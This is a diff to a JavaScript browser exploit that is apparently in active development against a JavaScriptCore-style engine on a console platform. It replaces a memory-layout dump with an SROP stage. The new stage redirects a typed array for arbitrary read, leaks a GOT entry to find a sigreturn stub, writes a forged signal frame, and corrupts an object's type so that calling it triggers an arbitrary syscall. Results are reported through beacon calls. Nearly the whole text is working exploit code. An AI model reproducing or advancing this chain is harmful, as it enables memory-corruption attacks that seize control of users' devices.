@@ -5,7 +5,7 @@
 function bs(t){try{navigator.sendBeacon('/beacon/T14V-'+encodeURIComponent(t),'');}catch(e){}}
 function bh(t,v){bs(t+'='+hex(v));}
 bs('BOOT');
-/* v327p: dump d2 layout (64B) — find nativeFunction offset for SROP redirect */
+/* v327q: SROP via morph dispatch — sigreturn(vmv) for arbitrary syscall */
 /* bs('Q10STUB'); */
 var K=512,PF=150,SZ=192,fired=false,faces=null,AT=0;
 
@@ -319,44 +319,59 @@ function phase(){
           var face1=faces[zi];
           /* v318: no null sweep + setTimeout(0) — proven recipe from v317g */
           setTimeout(function(){
-          // v327p: dump d2 layout (64B) — find nativeFunction offset for SROP redirect
-          // SROP proven v324Y (mprotect EPERM). Need to map d2 to redirect sigreturn.
-          // d2 layout: +0x00 JSCell, +0x08 butterfly, +0x10 m_vector, +0x18 m_length, +0x1C m_mode
-          // InternalFunction overlay: nativeFunction at unknown offset (probably +0x18 or +0x20)
+          // v327q: SROP via morph dispatch — sigreturn(vmv) for arbitrary syscall
+          // d2 layout (v327p): +0x10=nativeFunctionForCall, +0x28=globalObject(RDI)
+          // gBase=VT+0x106000, GOT[389]=T(close,low12=0xC10), SIG=T+0x19B0
           bh('SA',sa);bh('VT',vt);
-          // d2 is at offset d2 within h0 (relative to sa base)
-          // Dump d2+0x00 through d2+0x3F (64 bytes) as hex
-          var dh='';
-          for(var i=0;i<64;i++){
-            var cv=h0[d2+i].toString(16);if(cv.length<2)cv='0'+cv;dh=dh+cv;
-          }
-          // Split into 4 lines of 16 bytes each
-          bs('D2L1='+dh.substring(0,32));
-          bs('D2L2='+dh.substring(32,64));
-          bs('D2L3='+dh.substring(64,96));
-          bs('D2L4='+dh.substring(96,128));
-          // Extract and tag each qword
-          var rd48=function(arr,off){return arr[off]+arr[off+1]*0x100+arr[off+2]*0x10000+arr[off+3]*0x1000000+arr[off+4]*0x100000000+arr[off+5]*0x10000000000;};
-          for(var qi=0;qi<64;qi+=8){
-            var qv=rd48(h0,d2+qi);
-            var b6=h0[d2+qi+6];var b7=h0[d2+qi+7];
-            var tag='?';
-            if(qv===0)tag='Z';
-            else if(qv>0&&qv<0x100000)tag='C';
-            else if(qv>0x800000000&&qv<0x900000000&&b6===0&&b7===0)tag='V';
-            else if(qv>0x1000000000&&qv<0x800000000000&&b6===0&&b7===0)tag='G';
-            else tag='N';
-            bh('Q'+hx(qi)+'_'+tag,qv);
-          }
-          // Report key known values for comparison
-          bh('VMV',rd48(h0,d2+0x10));
-          bs('MLEN='+rd4u(d2+0x18));
-          bs('MODE='+rd4u(d2+0x1C));
-          // Also report d2's absolute address (sa + d2 offset in h0)
-          // d2 is an offset within h0 which starts at sa
-          bh('D2ABS',sa+d2);
+          var gBase=vt+0x106000;
+          // rdr: redirect varr to read arbitrary address
+          var rdr=function(a,l){wr6(d2+0x10,a);h0[d2+0x18]=l&0xFF;h0[d2+0x19]=(l>>8)&0xFF;h0[d2+0x1A]=(l>>16)&0xFF;h0[d2+0x1B]=0;};
+          var xr=function(){var xi;for(xi=0;xi<6;xi++)h0[d2+0x10+xi]=omv[xi];h0[d2+0x18]=oml&0xFF;h0[d2+0x19]=(oml>>8)&0xFF;h0[d2+0x1A]=(oml>>16)&0xFF;h0[d2+0x1B]=(oml>>24)&0xFF;};
+          // Phase 1: read T389 from GOT
+          rdr(gBase+0xC28,8);
+          var T=varr[0]+varr[1]*0x100+varr[2]*0x10000+varr[3]*0x1000000+varr[4]*0x100000000+varr[5]*0x10000000000;
+          xr();
+          bh('T',T);
+          if((T%4096)!==0xC10){bs('TBAD='+hex(T%4096));bs('DONE');return;}
+          var SIG=T+0x19B0;
+          bh('SIG',SIG);
+          // Phase 2: write SROP frame at vmv (ucontext_t: sigmask@+0, mcontext@+0x10)
+          var fi;for(fi=0;fi<232;fi++)h0[voff+fi]=0;
+          // mc_rax=20 (SYS_getpid) — harmless probe syscall
+          wr6(voff+0x48,20);
+          // mc_rip=0xDEAD — crash after syscall (expected)
+          wr6(voff+0xB0,0xDEAD);
+          // mc_cs=0x43 (Orbis, confirmed v324X)
+          wr6(voff+0xB8,0x43);
+          // spillover past 192B buffer:
+          // mc_rflags=0x202 (IF set)
+          wr6(voff+0xC0,0x202);
+          // mc_rsp=sa (writable heap address)
+          wr6(voff+0xC8,sa);
+          // mc_ss=0x3B (Orbis)
+          wr6(voff+0xD0,0x3B);
+          // mc_len=0x480 (Orbis, confirmed v324X)
+          wr6(voff+0xD8,0x480);
+          // mc_fpformat=0x10002 (Orbis, confirmed v324X)
+          wr6(voff+0xE0,0x10002);
+          bs('FRM');
+          // Phase 3: morph dispatch — sigreturn(vmv)
+          // d2+0x10 = nativeFunctionForCall = SIG (sigreturn stub)
+          wr6(d2+0x10,SIG);
+          // d2+0x28 = globalObject = vmv (passed as RDI → frame address)
+          wr6(d2+0x28,vmv);
+          // JSType 0x28 → 0x1B (InternalFunction)
+          h0[d2+5]=0x1B;
+          bs('GO');
+          // Oracle: GO+noRET = SROP consumed frame (SUCCESS)
+          //         GO+RET   = sigreturn returned EINVAL (frame or RDI wrong)
+          //         GO+EX    = dispatch threw (offset wrong)
+          try{varr();}catch(e){bs('EX='+(e.message||'').substring(0,20));}
+          bs('RET');
+          // cleanup (unreachable if SROP succeeded — crash at mc_rip=0xDEAD)
+          h0[d2+5]=0x28;xr();wr6(d2+0x28,0x58);
           bs('DONE');
-          document.getElementById('O').textContent='v327p DONE';
+          document.getElementById('O').textContent='v327q DONE';
           },0);
         }
         setTimeout(initScan,20);
